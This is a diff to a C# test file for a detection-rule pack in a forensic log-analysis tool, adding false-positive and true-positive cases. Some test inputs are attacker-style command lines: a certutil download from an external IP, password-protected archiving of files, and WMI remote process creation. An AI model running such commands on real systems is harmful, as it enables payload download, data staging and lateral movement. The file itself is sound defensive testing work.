@@ -414,6 +414,15 @@ public sealed class ShippedRulePackTests(ITestOutputHelper output)
         ("w3wp.exe", @"C:\Windows\System32\net.exe use Z: \\server\share", "", ""),
         ("w3wp.exe", @"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /noconfig /fullpaths @""C:\Windows\Temp\x.cmdline""", "", ""),
         ("w3wp.exe", @"C:\Windows\System32\cmd.exe /c net use \\internet\share", "win_webserver_starts_shell.yml", "linia de comandă pornită de serverul web (nivel mediu)"),
+        ("svchost.exe", @"C:\Windows\System32\certutil.exe -urlcache http://crl.example.invalid/root.crl delete", "", ""),
+        ("explorer.exe", @"""C:\Program Files\7-Zip\7z.exe"" a -mx9 D:\arhiva\luna.7z C:\Docs\raport-p1.docx", "", ""),
+        ("explorer.exe", @"""C:\Program Files\WinRAR\WinRAR.exe"" a -ep1 -m5 D:\arhiva\luna.rar C:\Docs", "", ""),
+        ("cmd.exe", "quser", "", ""),
+        ("cmd.exe", "wmic /node:localhost os get caption", "", ""),
+        ("cmd.exe", "cscript C:\\Scripts\\logon.vbs /log:C:\\Windows\\Temp\\logon.log", "", ""),
+        ("CcmExec.exe", @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -ExecutionPolicy Bypass -File ""C:\Windows\CCM\SystemTemp\a.ps1""", "", ""),
+        ("Microsoft.Management.Services.IntuneWindowsAgent.exe", @"C:\Windows\System32\cmd.exe /c C:\Windows\IMECache\x\install.cmd", "", ""),
+        // what this application itself runs while collecting and containing
         ("LogAnalyzer.exe", @"C:\Windows\System32\reg.exe save HKLM\SYSTEM C:\Cases\C1\Raw\Registry\SYSTEM /y", "win_reg_save_system.yml", "colectarea de probe a aplicației (nivel scăzut)"),
         ("LogAnalyzer.exe", @"C:\Windows\System32\reg.exe save HKLM\SOFTWARE C:\Cases\C1\Raw\Registry\SOFTWARE /y", "", ""),
         ("LogAnalyzer.exe", @"C:\Windows\System32\reg.exe save HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System C:\Cases\C1\Raw\Registry\uac /y", "", ""),
@@ -459,6 +468,46 @@ public sealed class ShippedRulePackTests(ITestOutputHelper output)
     {
         Assert.True(Silent("win_sqlserver_starts_recon.yml", "cmd.exe", line, Sql), line);
         Assert.True(Silent("win_webserver_starts_recon.yml", "cmd.exe", line, Web), line);
+    }
+
+    [Theory]
+    // finding 3: Windows Update and administrators clearing the CRL cache
+    [InlineData("win_certutil_download.yml", "certutil.exe", "certutil -urlcache http://crl.example.invalid/a.crl delete", false)]
+    [InlineData("win_certutil_download.yml", "certutil.exe", "CERTUTIL /URLCACHE HTTP://crl.example.invalid/a.crl  DELETE ", false)]
+    [InlineData("win_certutil_download.yml", "certutil.exe", "certutil -urlcache -f http://203.0.113.7/delete out.bin", true)]
+    // finding 4: only the add command, only a password switch with a value
+    [InlineData("win_archive_with_password.yml", "7z.exe", "7z a -pSecret x.7z f", true)]
+    [InlineData("win_archive_with_password.yml", "rar.exe", "rar a -hpSecret x.rar f", true)]
+    [InlineData("win_archive_with_password.yml", "7z.exe", "\"C:\\Program Files\\7-Zip\\7z.exe\"  A  -mx9 \"-pdoua cuvinte\" x.7z f", true)]
+    [InlineData("win_archive_with_password.yml", "rar.exe", "C:\\Program Files\\WinRAR\\rar.exe a -w\"C:\\t dir\" -p\"Secret\" x.rar f", true)]
+    [InlineData("win_archive_with_password.yml", "7z.exe", "7z x d.7z -pSecret a b", false)]
+    [InlineData("win_archive_with_password.yml", "7z.exe", "7z e d.7z -oC:\\t a -pSecret", false)]
+    [InlineData("win_archive_with_password.yml", "rar.exe", "rar A -HPSecret x.rar f", true)]
+    [InlineData("win_archive_with_password.yml", "rar.exe", "rar a -p- x.rar f", false)]
+    [InlineData("win_archive_with_password.yml", "rar.exe", "rar a -hp x.rar f", false)]
+    [InlineData("win_archive_with_password.yml", "7z.exe", "7z a -t7z -mpass=2 out.7z raport-p1.pdf", false)]
+    [InlineData("win_archive_with_password.yml", "7z.exe", "7z a out.7z \"anexa -pagini.pdf\"", false)]
+    // finding 6: the own station named as localhost
+    [InlineData("win_wmi_remote_process_create.yml", "WMIC.exe", "wmic /node:localhost process call create x.exe", false)]
+    [InlineData("win_wmi_remote_process_create.yml", "WMIC.exe", "wmic /NODE:\"127.0.0.1\" process call create x.exe", false)]
+    [InlineData("win_wmi_remote_process_create.yml", "WMIC.exe", "wmic -node:. process call create x.exe", false)]
+    [InlineData("win_wmi_remote_process_create.yml", "WMIC.exe", "wmic /node:localhost,srv process call create x.exe", true)]
+    [InlineData("win_wmi_remote_process_create.yml", "WMIC.exe", "wmic /node:127.0.0.10 process call create x.exe", true)]
+    [InlineData("win_wmi_process_create.yml", "WMIC.exe", "wmic /node:localhost process call create x.exe", true)]
+    [InlineData("win_wmi_process_create.yml", "WMIC.exe", "wmic /node:srv process call create x.exe", false)]
+    // finding 7: folder and extension in one token
+    [InlineData("win_script_host_download_temp.yml", "cscript.exe", "cscript C:\\Scripts\\logon.vbs /log:C:\\Windows\\Temp\\logon.log", false)]
+    [InlineData("win_script_host_download_temp.yml", "wscript.exe", "wscript \"C:\\Temp\\in\" \"C:\\Scripts\\a.js\"", false)]
+    [InlineData("win_script_host_download_temp.yml", "wscript.exe", "wscript //b \"C:\\Users\\user\\Downloads\\nota de plata.JSE\"", true)]
+    [InlineData("win_script_host_download_temp.yml", "cscript.exe", "cscript C:/Users/user/AppData/Local/Temp/a.wsf", true)]
+    public void A_command_line_fires_its_rule_only_for_what_the_rule_names(string file, string image, string line, bool fires) =>
+        Assert.True(fires ? Fires(file, image, line, "explorer.exe") : Silent(file, image, line, "explorer.exe"), line);
+
+    [Fact]
+    public void The_cloud_copy_title_does_not_claim_a_direction()
+    {
+        var titles = SigmaRules().Where(r => Path.GetFileName(r.Identity.Source) == "win_cloud_sync_tool_upload.yml").Select(r => r.Title).ToList();
+        Assert.All(titles, t => Assert.Contains("între stație și un depozit la distanță", t));
     }
 
     [Fact]
